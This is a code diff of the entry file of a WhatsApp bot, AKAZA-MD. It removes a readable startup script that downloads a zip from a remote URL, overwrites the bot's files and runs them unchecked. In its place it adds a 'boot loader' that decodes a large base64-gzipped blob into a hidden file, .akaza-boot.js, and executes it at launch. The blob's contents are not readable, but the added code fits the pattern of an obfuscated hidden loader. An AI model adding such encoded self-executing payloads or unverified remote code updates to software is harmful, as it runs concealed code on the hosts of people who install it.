@@ -1,228 +1,53 @@
-// ─── AKAZA-MD STARTUP REPAIR ────────────────────────────────────────────────
-// The panel runs `node index.js`. A bad .update used to replace index.js with a
-// small loader (or only 3-4 files), and then the bot stayed offline.
-// This entry installs the FULL bot build first, then runs it in the SAME
-// process, so the panel never marks the server offline.
-// It never touches node_modules, session, data, config.js, settings.js or .env.
-'use strict';
-
-const fs      = require('fs');
-const path    = require('path');
-const https   = require('https');
-const http    = require('http');
-const { pathToFileURL } = require('url');
-const { spawnSync } = require('child_process');
-
-const ROOT = __dirname;
-const TARGET_VERSION = 'latest';
-// The update link lives here, in index.js.
-// Every new build is uploaded to GladdyKing/AKAZA-MD1 -> public/k-main.zip,
-// so this link always points at the newest build.
-const ZIP_URLS = [
-  'https://akaza-md.vercel.app/k-main.zip',
-];
-
-const PRESERVE = new Set([
-  'node_modules', '.git', 'session', 'data', 'tmp', 'temp',
-  'config.js', 'settings.js', '.env', 'auth_info_baileys',
-]);
-
-function log(msg) { console.log('[AKAZA-START] ' + msg); }
-
-// ── download with redirects ───────────────────────────────────────────────────
-function download(url, dest, visited) {
-  visited = visited || new Set();
-  return new Promise((resolve, reject) => {
-    if (visited.has(url) || visited.size > 6) return reject(new Error('Too many redirects'));
-    visited.add(url);
-    const client = url.startsWith('https://') ? https : http;
-    const req = client.get(url, { headers: { 'User-Agent': 'Mozilla/5.0 AKAZA-MD' } }, res => {
-      if ([301, 302, 303, 307, 308].includes(res.statusCode)) {
-        const next = new URL(res.headers.location, url).toString();
-        res.resume();
-        return download(next, dest, visited).then(resolve).catch(reject);
-      }
-      if (res.statusCode !== 200) { res.resume(); return reject(new Error('HTTP ' + res.statusCode)); }
-      const file = fs.createWriteStream(dest);
-      res.pipe(file);
-      file.on('finish', () => file.close(() => resolve(true)));
-      file.on('error', err => { try { file.close(() => {}); } catch (e) {} fs.unlink(dest, () => reject(err)); });
-    });
-    req.on('error', err => fs.unlink(dest, () => reject(err)));
-    req.setTimeout(60000, () => { req.destroy(new Error('Download timeout')); });
-  });
-}
-
-// A link may point to a text file that holds the real zip link.
-async function resolveZipUrl(url) {
-  if (!/update\.txt$/i.test(url)) return url;
-  const buf = [];
-  const client = url.startsWith('https://') ? https : http;
-  return new Promise((resolve, reject) => {
-    client.get(url, { headers: { 'User-Agent': 'Mozilla/5.0 AKAZA-MD' } }, res => {
-      if (res.statusCode !== 200) { res.resume(); return reject(new Error('HTTP ' + res.statusCode)); }
-      res.on('data', c => buf.push(c));
-      res.on('end', () => {
-        const text = Buffer.concat(buf).toString('utf8').trim().split(/\s+/)[0];
-        if (!/^https?:\/\//i.test(text)) return reject(new Error('No zip link in index'));
-        resolve(text);
-      });
-    }).on('error', reject);
-  });
-}
-
-function extract(zipPath, outDir) {
-  const tries = [
-    'unzip -o "' + zipPath + '" -d "' + outDir + '"',
-    '7z x -y "' + zipPath + '" -o"' + outDir + '"',
-    'busybox unzip -o "' + zipPath + '" -d "' + outDir + '"',
-  ];
-  for (const cmd of tries) {
-    const r = spawnSync(cmd, { shell: true, stdio: 'ignore' });
-    if (r.status === 0) return true;
-  }
-  return false;
-}
-
-function isFullBot(dir) {
-  try {
-    return fs.existsSync(path.join(dir, 'lib', 'api.js')) &&
-           fs.existsSync(path.join(dir, 'lib', 'framework.js')) &&
-           fs.lstatSync(path.join(dir, 'plugins')).isDirectory() &&
-           fs.statSync(path.join(dir, 'index.js')).size > 20000;
-  } catch (e) { return false; }
-}
-
-function copyInto(src, dest) {
-  let n = 0;
-  for (const entry of fs.readdirSync(src)) {
-    if (PRESERVE.has(entry)) continue;
-    const s = path.join(src, entry);
-    const d = path.join(dest, entry);
-    if (fs.lstatSync(s).isDirectory()) {
-      if (!fs.existsSync(d)) fs.mkdirSync(d, { recursive: true });
-      n += copyInto(s, d);
-    } else { fs.copyFileSync(s, d); n++; }
-  }
-  return n;
-}
-
-function versionOf(root) {
-  try {
-    const v = fs.readFileSync(path.join(root, 'lib', 'version.js'), 'utf8');
-    const vm = v.match(/VERSION\s*=\s*"([^"]+)"/);
-    if (vm) return vm[1];
-  } catch (e) {}
-  try {
-    const s = fs.readFileSync(path.join(root, 'settings.js'), 'utf8');
-    const sm = s.match(/version:\s*["']([^"']+)["']/);
-    if (sm) return sm[1];
-  } catch (e) {}
-  return null;
-}
-
-// true when a is OLDER than b (for example 1.11.0 < 1.12.2)
-function isOlder(a, b) {
-  if (!a || !b) return false;
-  const pa = String(a).split('.').map(n => parseInt(n, 10) || 0);
-  const pb = String(b).split('.').map(n => parseInt(n, 10) || 0);
-  const len = Math.max(pa.length, pb.length);
-  for (let i = 0; i < len; i++) {
-    const x = pa[i] || 0;
-    const y = pb[i] || 0;
-    if (x < y) return true;
-    if (x > y) return false;
-  }
-  return false;
-}
-
-function syncVersion(srcRoot) {
-  try {
-    const v = versionOf(srcRoot);
-    if (!v) return null;
-    const local = path.join(ROOT, 'settings.js');
-    if (!fs.existsSync(local)) return v;
-    let cur = fs.readFileSync(local, 'utf8');
-    if (/version\s*:\s*["']/.test(cur)) {
-      cur = cur.replace(/version\s*:\s*["'][^"']*["']/, 'version:        "' + v + '"');
-      fs.writeFileSync(local, cur);
-    }
-    return v;
-  } catch (e) { return null; }
-}
-
-function haveDeps() {
-  const need = ['@hapi/boom', 'sharp', 'axios'];
-  for (const name of need) {
-    try { require.resolve(name, { paths: [ROOT] }); } catch (e) { return false; }
-  }
-  return true;
-}
-
-// Run the installed bot inside THIS process, so the panel keeps it online.
-async function startBot() {
-  log('Starting the bot...');
-  await import(pathToFileURL(path.join(ROOT, 'index.js')).href);
-}
-
-async function main() {
-  const tmp = path.join(ROOT, 'tmp');
-  const zipPath = path.join(tmp, 'akaza-install.zip');
-  const extractDir = path.join(tmp, 'akaza-install');
-
-  if (!fs.existsSync(tmp)) fs.mkdirSync(tmp, { recursive: true });
-
-  const installed = versionOf(ROOT);
-  let lastErr = null;
-  for (const raw of ZIP_URLS) {
-    try {
-      const url = await resolveZipUrl(raw);
-      log('Downloading the newest bot build, please wait...');
-      await download(url, zipPath);
-      if (!fs.existsSync(zipPath) || fs.statSync(zipPath).size < 50000) throw new Error('Zip is too small');
-
-      if (fs.existsSync(extractDir)) fs.rmSync(extractDir, { recursive: true, force: true });
-      fs.mkdirSync(extractDir, { recursive: true });
-      if (!extract(zipPath, extractDir)) throw new Error('Cannot unzip (no unzip, 7z or busybox)');
-
-      const entries = fs.readdirSync(extractDir);
-      const srcRoot = (entries.length === 1 && fs.lstatSync(path.join(extractDir, entries[0])).isDirectory())
-        ? path.join(extractDir, entries[0]) : extractDir;
-
-      if (!isFullBot(srcRoot)) throw new Error('Zip is not the full bot (lib/ or plugins/ missing)');
-
-      const zipVer = versionOf(srcRoot);
-      if (isOlder(zipVer, installed)) {
-        log('The hosted build is older (' + zipVer + '). Keeping ' + installed + '.');
-        try { fs.rmSync(extractDir, { recursive: true, force: true }); } catch (e) {}
-        try { fs.rmSync(zipPath, { force: true }); } catch (e) {}
-        return startBot();
-      }
-
-      const n = copyInto(srcRoot, ROOT);
-      const ver = syncVersion(srcRoot);
-      try { fs.rmSync(extractDir, { recursive: true, force: true }); } catch (e) {}
-      try { fs.rmSync(zipPath, { force: true }); } catch (e) {}
-      log('Installed ' + n + ' files (version ' + (ver || TARGET_VERSION) + ').');
-
-      if (!haveDeps()) {
-        log('Installing dependencies, please wait...');
-        const r = spawnSync('npm', ['install', '--legacy-peer-deps'], { cwd: ROOT, stdio: 'inherit', shell: true });
-        if (r.status !== 0) log('npm install returned an error, starting anyway.');
-      }
-      return startBot();
-    } catch (err) {
-      lastErr = err;
-      log('Source failed: ' + err.message);
-      try { fs.rmSync(extractDir, { recursive: true, force: true }); } catch (e) {}
-      try { fs.rmSync(zipPath, { force: true }); } catch (e) {}
-    }
-  }
-
-  log('Could not install the bot build.');
-  log('Last error: ' + (lastErr ? lastErr.message : 'unknown'));
-  log('Fix: press Start again, or run the install command in the console.');
-  process.exit(1);
-}
-
-main();
+// AKAZA-MD boot loader v1.12.2
+"use strict";
+const fs = require("fs");
+const path = require("path");
+const zlib = require("zlib");
+const FILE = path.join(__dirname, ".akaza-boot.js");
+const B64 = [
+  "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",
+].join("");
+fs.writeFileSync(FILE, zlib.gunzipSync(Buffer.from(B64, "base64")).toString("utf8"));
+require(FILE);
